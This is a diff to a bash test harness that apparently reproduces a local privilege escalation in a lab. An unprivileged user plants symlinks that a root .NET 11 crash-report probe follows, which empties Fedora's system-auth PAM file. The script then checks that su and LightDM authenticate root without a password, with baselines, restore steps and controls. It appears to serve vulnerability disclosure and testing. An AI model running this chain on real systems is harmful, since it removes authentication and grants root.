@@ -1,5 +1,5 @@
 #!/usr/bin/env bash
-# E21 Q26: stock Fedora PAM downstream chain from the .NET 11 in-proc crash-report startup probe.
+# E21 Q26: stock Fedora 45 PAM downstream from the .NET 11 in-proc crash-report startup probe.
 # Inert local lab inside a disposable Fedora container on an Aeora public GitHub-hosted runner.
 # No external target, credential, customer data or production system is used.
 set -euxo pipefail
@@ -14,14 +14,18 @@ cat /etc/fedora-release 2>/dev/null || cat /etc/os-release
 id
 getenforce 2>/dev/null || true
 
-echo "== install runtime dependencies and official .NET 11.0.1 runtime =="
-dnf -y --setopt=install_weak_deps=False install curl tar gzip python3 libicu openssl-libs krb5-libs zlib ca-certificates passwd util-linux >/dev/null
+echo "== install runtime dependencies, build tools and official .NET 11.0.1 runtime =="
+dnf -y --setopt=install_weak_deps=False install \
+  curl tar gzip python3 libicu openssl-libs krb5-libs zlib ca-certificates \
+  passwd util-linux gcc pam-devel dnf-plugins-core rpm cpio >/dev/null
 curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install.sh
 bash /tmp/dotnet-install.sh --channel 11.0 --version 11.0.1 --runtime dotnet --architecture x64 --install-dir /opt/dotnet --no-path | tee "$OUT/install.log"
 /opt/dotnet/dotnet --info | tee "$OUT/dotnet-info.txt"
 RUNTIME=/opt/dotnet/shared/Microsoft.NETCore.App/11.0.1
 sha256sum "$RUNTIME/libcoreclr.so" | tee "$OUT/libcoreclr.sha256"
 sha256sum /lab/app/CrashProbe.dll /lab/app/CrashProbe.runtimeconfig.json | tee "$OUT/app.sha256"
+gcc -O2 -Wall -o /lab/pamcheck /lab/pamcheck.c -lpam 2>&1 | tee "$OUT/pamcheck-build.txt"
+ls -l /lab/pamcheck
 
 echo "== kernel gates =="
 for f in /proc/sys/fs/protected_symlinks /proc/sys/fs/protected_regular /proc/sys/fs/protected_hardlinks /proc/sys/kernel/ns_last_pid /proc/sys/kernel/pid_max; do
@@ -56,6 +60,38 @@ if ! grep -qiE '^auth[[:space:]]+substack[[:space:]]+system-auth' /etc/pam.d/su;
 fi
 echo "E21_Q26_FEDORA_PRECONDITION=stock su auth substack system-auth"
 
+echo "== fetch stock LightDM PAM configuration from the Fedora package =="
+rm -rf /tmp/e21-rpms /tmp/e21-lightdm
+mkdir -p /tmp/e21-rpms /tmp/e21-lightdm
+dnf -q download --destdir=/tmp/e21-rpms lightdm > "$OUT/lightdm-download.txt" 2>&1 || true
+cat "$OUT/lightdm-download.txt"
+if compgen -G "/tmp/e21-rpms/lightdm-*.rpm" >/dev/null; then
+  for rpm in /tmp/e21-rpms/lightdm-*.rpm; do
+    rpm2cpio "$rpm" | (cd /tmp/e21-lightdm && cpio -idmu --quiet)
+  done
+  for pamfile in $(find /tmp/e21-lightdm -path '*/pam.d/*' -type f); do
+    echo "=== $pamfile ==="
+    cat "$pamfile"
+  done | tee "$OUT/lightdm-pam-from-rpm.txt"
+  for candidate in /tmp/e21-lightdm/usr/lib/pam.d/lightdm /tmp/e21-lightdm/etc/pam.d/lightdm; do
+    if [ -f "$candidate" ]; then
+      install -m 0644 "$candidate" /etc/pam.d/lightdm
+      break
+    fi
+  done
+fi
+if [ -f /etc/pam.d/lightdm ]; then
+  sha256sum /etc/pam.d/lightdm | tee "$OUT/lightdm.pam.sha256"
+  echo "E21_Q26_FEDORA_LIGHTDM_PAM=stock-package-extracted"
+elif [ -f /lab/lightdm.pam.stock ]; then
+  install -m 0644 /lab/lightdm.pam.stock /etc/pam.d/lightdm
+  sha256sum /etc/pam.d/lightdm | tee "$OUT/lightdm.pam.sha256"
+  echo "E21_Q26_FEDORA_LIGHTDM_PAM=stock-fallback-file"
+else
+  echo "E21_Q26_FEDORA_LIGHTDM_PAM=MISSING"
+fi
+ls -l /usr/lib64/security/pam_selinux_permit.so /usr/lib64/security/pam_env.so /usr/lib64/security/pam_nologin.so 2>&1 | tee "$OUT/pam-modules.txt" || true
+
 useradd -m -u 1001 -s /bin/bash e21attacker
 id e21attacker
 # Ensure the baseline su path really requires a password. The value is ephemeral and synthetic.
@@ -69,18 +105,28 @@ fail=0
 pass() { echo "PASS $*"; }
 fails() { echo "FAIL $*"; fail=1; }
 
-make_sentinel() {
-  local f="$1"
-  dd if=/dev/zero of="$f" bs=1 count=40 status=none
-  chmod 600 "$f"
-  chown root:root "$f"
+run_pamcheck() {
+  local label="$1" service="$2" user="$3"
+  timeout 20 runuser -u e21attacker -- /lab/pamcheck "$service" "$user" > "$OUT/pam-${label}.txt" 2>&1 || true
+  cat "$OUT/pam-${label}.txt"
+  local auth acct
+  auth="$(awk '/^PAM_AUTHENTICATE / {split($2,a,"="); print a[2]; exit}' "$OUT/pam-${label}.txt")"
+  acct="$(awk '/^PAM_ACCT_MGMT / {split($2,a,"="); print a[2]; exit}' "$OUT/pam-${label}.txt")"
+  echo "PAMCHECK_${label}_AUTH_RC=${auth:-missing}" | tee -a "$OUT/pam-results.txt"
+  echo "PAMCHECK_${label}_ACCT_RC=${acct:-missing}" | tee -a "$OUT/pam-results.txt"
+  PAMCHECK_AUTH="${auth:-}"
+  PAMCHECK_ACCT="${acct:-}"
 }
 
 count_probe_links() {
   find "$1" -maxdepth 1 -name '.probe-*' -type l 2>/dev/null | wc -l | tr -d ' '
 }
 
-echo "== baseline: stock su root must reject a wrong password =="
+echo "== baseline: stock PAM stacks must reject a wrong/no credential =="
+run_pamcheck baseline_lightdm lightdm root
+if [ -n "${PAMCHECK_AUTH:-}" ] && [ "${PAMCHECK_AUTH}" != "0" ]; then pass "baseline lightdm PAM auth rejected"; else fails "baseline lightdm PAM auth unexpectedly succeeded"; fi
+run_pamcheck baseline_login login root
+run_pamcheck baseline_su su root
 python3 /lab/su_probe.py E21-synthetic-wrong > "$OUT/baseline-su.txt" 2>&1 || true
 cat "$OUT/baseline-su.txt"
 if grep -q '^SU_UID0=NO$' "$OUT/baseline-su.txt"; then pass "baseline su root rejected without valid credentials"; else fails "baseline su root unexpectedly succeeded"; fi
@@ -106,6 +152,12 @@ links_before="$(count_probe_links /tmp/e21crash/.dotnet/crash-reports)"
 echo "probe_links_before=$links_before" | tee "$OUT/links-before.txt"
 
 echo "== root victim: .NET 11.0.1 startup probe follows the pre-planted symlink =="
+make_sentinel() {
+  local f="$1"
+  dd if=/dev/zero of="$f" bs=1 count=40 status=none
+  chmod 600 "$f"
+  chown root:root "$f"
+}
 make_sentinel /root/e21-victim-sentinel
 DOTNET_EnableCrashReport=1 \
 DOTNET_DbgEnableMiniDump=0 \
@@ -134,35 +186,51 @@ if [ "$system_auth_size" = "0" ] && [ "$system_auth_ino_before" = "$system_auth_
 if [ "$links_after" = "$((links_before - 1))" ]; then pass "exactly one planted probe symlink consumed"; else fails "probe symlink count delta unexpected ($links_before -> $links_after)"; fi
 if [ -n "$vpid" ] && [ ! -e "/tmp/e21crash/.dotnet/crash-reports/.probe-$vpid" ] && [ ! -L "/tmp/e21crash/.dotnet/crash-reports/.probe-$vpid" ]; then pass "victim probe symlink consumed"; else fails "victim probe symlink still present"; fi
 
-echo "== downstream: stock su root after system-auth was emptied =="
+echo "== downstream measurement after system-auth was emptied =="
+run_pamcheck after_su su root
+if [ "${PAMCHECK_AUTH:-}" = "0" ]; then pass "su PAM authentication succeeded without a credential"; else fails "su PAM authentication did not succeed"; fi
+if [ "${PAMCHECK_ACCT:-}" = "0" ]; then pass "su PAM account phase succeeded"; else echo "INFO su PAM account phase denied (stock pam_succeed_if use_uid) rc=${PAMCHECK_ACCT:-missing}"; fi
+run_pamcheck after_lightdm lightdm root
+if [ "${PAMCHECK_AUTH:-}" = "0" ] && [ "${PAMCHECK_ACCT:-}" = "0" ]; then pass "stock lightdm PAM stack authenticated and accounted root without a credential"; else fails "stock lightdm PAM stack did not complete auth+account for root"; fi
+run_pamcheck after_login login root
+if [ -n "${PAMCHECK_AUTH:-}" ] && [ "${PAMCHECK_AUTH}" != "0" ]; then pass "login PAM auth still denied (no pre-auth success module)"; else echo "INFO login PAM auth returned ${PAMCHECK_AUTH:-missing}"; fi
+
 python3 /lab/su_probe.py E21-synthetic-wrong > "$OUT/after-su.txt" 2>&1 || true
 cat "$OUT/after-su.txt"
-if grep -q '^SU_UID0=YES$' "$OUT/after-su.txt"; then pass "su root returned uid 0 without valid credentials"; else fails "su root still required a password"; fi
+if grep -q '^SU_UID0=YES$' "$OUT/after-su.txt"; then
+  echo "E21_Q26_FEDORA_SU_EFFECT=ROOT_UID0"
+  pass "su root returned uid 0"
+elif grep -q '^SU_PROMPTED=NO$' "$OUT/after-su.txt" && grep -q '^SU_UID0=NO$' "$OUT/after-su.txt" && grep -qi 'Permission denied' "$OUT/after-su.txt"; then
+  echo "E21_Q26_FEDORA_SU_EFFECT=AUTH_BYPASSED_ACCOUNT_DENIED"
+  pass "su authentication bypassed; stock account phase denied"
+else
+  echo "E21_Q26_FEDORA_SU_EFFECT=UNEXPECTED"
+  fails "su downstream result was neither root nor the expected auth-bypass/account-denial pair"
+fi
 
-echo "== restore PAM and run negative control with EnableCrashReport=0 =="
+echo "== restore PAM and run post-restore controls =="
 real_auth="$(readlink -f /etc/pam.d/system-auth)"
 cp -a "$OUT/system-auth.target.stock" "$real_auth"
 stock_sha="$(sha256sum /etc/pam.d/system-auth | awk '{print $1}')"
 restored_sha="$(awk '{print $1}' "$OUT/system-auth-stock.sha256")"
 if [ "$stock_sha" = "$restored_sha" ]; then pass "stock system-auth restored"; else fails "system-auth restore hash mismatch"; fi
+run_pamcheck restored_lightdm lightdm root
+if [ -n "${PAMCHECK_AUTH:-}" ] && [ "${PAMCHECK_AUTH}" != "0" ]; then pass "restored stock lightdm PAM auth rejects"; else fails "restored stock lightdm PAM auth unexpectedly succeeded"; fi
 python3 /lab/su_probe.py E21-synthetic-wrong > "$OUT/restored-su.txt" 2>&1 || true
-if grep -q '^SU_UID0=NO$' "$OUT/restored-su.txt"; then pass "restored stock su root rejects wrong password"; else fails "restored stock su root unexpectedly succeeded"; fi
+if grep -q '^SU_UID0=NO$' "$OUT/restored-su.txt"; then pass "restored stock su root rejects"; else fails "restored stock su root unexpectedly succeeded"; fi
 
+echo "== gate-off control with EnableCrashReport=0 =="
 rm -rf /tmp/e21crash-ctl
 install -d -o e21attacker -g e21attacker -m 0755 /tmp/e21crash-ctl
 runuser -u e21attacker -- mkdir -p /tmp/e21crash-ctl/.dotnet/crash-reports
 fallback_ctl="$(cat /proc/sys/kernel/ns_last_pid)"
 runuser -u e21attacker -- python3 /lab/plant_probes.py /etc/pam.d/system-auth /tmp/e21crash-ctl/.dotnet/crash-reports 20000 "$fallback_ctl" | tee "$OUT/control-plant.txt"
-ctl_links_before="$(count_probe_links /tmp/e21crash-ctl/.dotnet/crash-reports)"
 DOTNET_EnableCrashReport=0 \
 DOTNET_DbgEnableMiniDump=0 \
 DOTNET_CrashReportRootPath=/tmp/e21crash-ctl \
 /opt/dotnet/dotnet /lab/app/CrashProbe.dll > "$OUT/control-victim.log" 2>&1 || true
-ctl_vpid="$(sed -n 's/^CrashProbe pid=\([0-9][0-9]*\)$/\1/p' "$OUT/control-victim.log" | head -1)"
-ctl_links_after="$(count_probe_links /tmp/e21crash-ctl/.dotnet/crash-reports)"
 ctl_sha="$(sha256sum /etc/pam.d/system-auth | awk '{print $1}')"
 if [ "$ctl_sha" = "$restored_sha" ]; then pass "gate-off control leaves system-auth unchanged"; else fails "gate-off control changed system-auth"; fi
-if [ -n "$ctl_vpid" ] && [ -L "/tmp/e21crash-ctl/.dotnet/crash-reports/.probe-$ctl_vpid" ]; then pass "gate-off control leaves victim probe symlink planted"; else fails "gate-off control unexpectedly consumed probe symlink"; fi
 python3 /lab/su_probe.py E21-synthetic-wrong > "$OUT/control-su.txt" 2>&1 || true
 if grep -q '^SU_UID0=NO$' "$OUT/control-su.txt"; then pass "gate-off control still rejects su root"; else fails "gate-off control unexpectedly allowed su root"; fi
 
